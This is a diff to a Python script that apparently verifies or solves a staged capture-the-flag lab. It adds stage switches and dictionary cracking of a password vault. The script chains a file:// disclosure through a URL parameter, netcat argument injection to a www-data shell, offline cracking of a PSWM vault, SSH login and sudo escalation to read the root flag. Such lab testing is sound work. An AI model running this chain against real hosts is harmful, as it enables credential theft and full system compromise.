@@ -7,6 +7,7 @@ import threading
 import time
 import urllib.parse
 import urllib.request
+from pathlib import Path
 
 import cryptocode
 import paramiko
@@ -16,6 +17,9 @@ EXPECTED_FILE=os.environ["EXPECTED_FILE_FLAG"]
 EXPECTED_WEB=os.environ["EXPECTED_WEB_FLAG"]
 EXPECTED_USER=os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT=os.environ["EXPECTED_ROOT_FLAG"]
+STAGE=os.getenv("DOWN_STAGE","integrated").lower()
+if STAGE not in {"file","web","user","root","integrated"}:
+    raise SystemExit("DOWN_STAGE must be file, web, user, root or integrated")
 TARGET_IP=socket.gethostbyname("down-target")
 with socket.socket(socket.AF_INET,socket.SOCK_DGRAM) as probe:
     probe.connect((TARGET_IP,80))
@@ -38,6 +42,9 @@ assert EXPECTED_FILE in file_disclosure, "File-read Flag not accessible through 
 print("PASS: Stage 1 original curl file:// disclosure -> exact independent File-read Flag; hidden TCP page")
 unprivileged_ssh_flag=html.unescape(request(fields={"url":"http:// file:///home/aleks/user.txt"}))
 assert EXPECTED_USER not in unprivileged_ssh_flag, "SSH Flag unexpectedly readable as www-data"
+if STAGE == "file":
+    print("PASS: independent File Read Challenge stopped after its Flag")
+    raise SystemExit(0)
 
 server=socket.socket(socket.AF_INET,socket.SOCK_STREAM)
 server.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)
@@ -73,6 +80,9 @@ thread.join(19)
 shell=output["bytes"].decode("utf-8",errors="replace")
 assert "uid=33(www-data)" in shell and EXPECTED_WEB in shell,(output["error"],shell[:1000])
 print("PASS: Stage 2 actual netcat argument injection -> www-data -> independent Web Shell Flag")
+if STAGE == "web":
+    print("PASS: independent TCP Diagnostics Challenge stopped after cumulative File Read + Web Execution Flags")
+    raise SystemExit(0)
 
 # Read from the filesystem, not a synthetic API or fixture.
 vault=html.unescape(request(fields={"url":"http:// file:///home/aleks/.local/share/pswm/pswm"}))
@@ -83,16 +93,23 @@ cipher=match.group(1)
 assert cipher.count("*")==3
 master=None
 plaintext=None
-for guess in ("password","admin","flower","letmein"):
+wordlist=Path("/app/password-candidates.txt")
+assert wordlist.is_file() and wordlist.stat().st_size > 0, "PSWM test dictionary is missing"
+attempts=0
+for guess in wordlist.read_text(encoding="utf-8").splitlines():
+    guess=guess.strip()
+    if not guess:
+        continue
+    attempts += 1
     text=cryptocode.decrypt(cipher,guess)
     if text:
         master,plaintext=guess,text
         break
-assert master and plaintext and "aleks@down" in plaintext
+assert master and plaintext and "aleks@down" in plaintext, f"PSWM dictionary failed after {attempts} candidates"
 entry=[line.split("\t") for line in plaintext.splitlines() if line.startswith("aleks@down\t")]
 assert len(entry)==1 and len(entry[0])==3 and entry[0][1]=="aleks",repr(plaintext)
 password=entry[0][2]
-print("PASS: original cryptocode encrypted PSWM vault decrypted with candidate master password")
+print(f"PASS: offline cryptocode PSWM dictionary recovery after {attempts} candidates")
 
 ssh=paramiko.SSHClient()
 ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
@@ -109,6 +126,10 @@ assert status==0 and identity.strip()=="aleks"
 status,ssh_flag=ssh_run("cat /home/aleks/user.txt")
 assert status==0 and EXPECTED_USER in ssh_flag, "Real aleks SSH user cannot retrieve protected User Flag"
 print("PASS: Stage 3 PSWM password recovery -> real SSH aleks -> independent SSH User Flag")
+if STAGE == "user":
+    ssh.close()
+    print("PASS: independent Credential Recovery Challenge stopped after cumulative File Read + Web Execution + User Flags")
+    raise SystemExit(0)
 status,forbidden=ssh_run("cat /root/root.txt")
 assert status!=0,"Unprivileged SSH account can read root Flag"
 stdin,stdout,stderr=ssh.exec_command("sudo -S -p '' /bin/sh -c 'id -u; cat /root/root.txt'",get_pty=True,timeout=15)
@@ -119,3 +140,4 @@ assert stdout.channel.recv_exit_status()==0,escalated
 assert "0" in escalated.splitlines() and EXPECTED_ROOT in escalated,escalated
 ssh.close()
 print("PASS: Stage 4 original sudo with password -> UID 0 -> independent Root Flag")
+print(f"PASS: independent {STAGE} Challenge completed its cumulative Flag path")
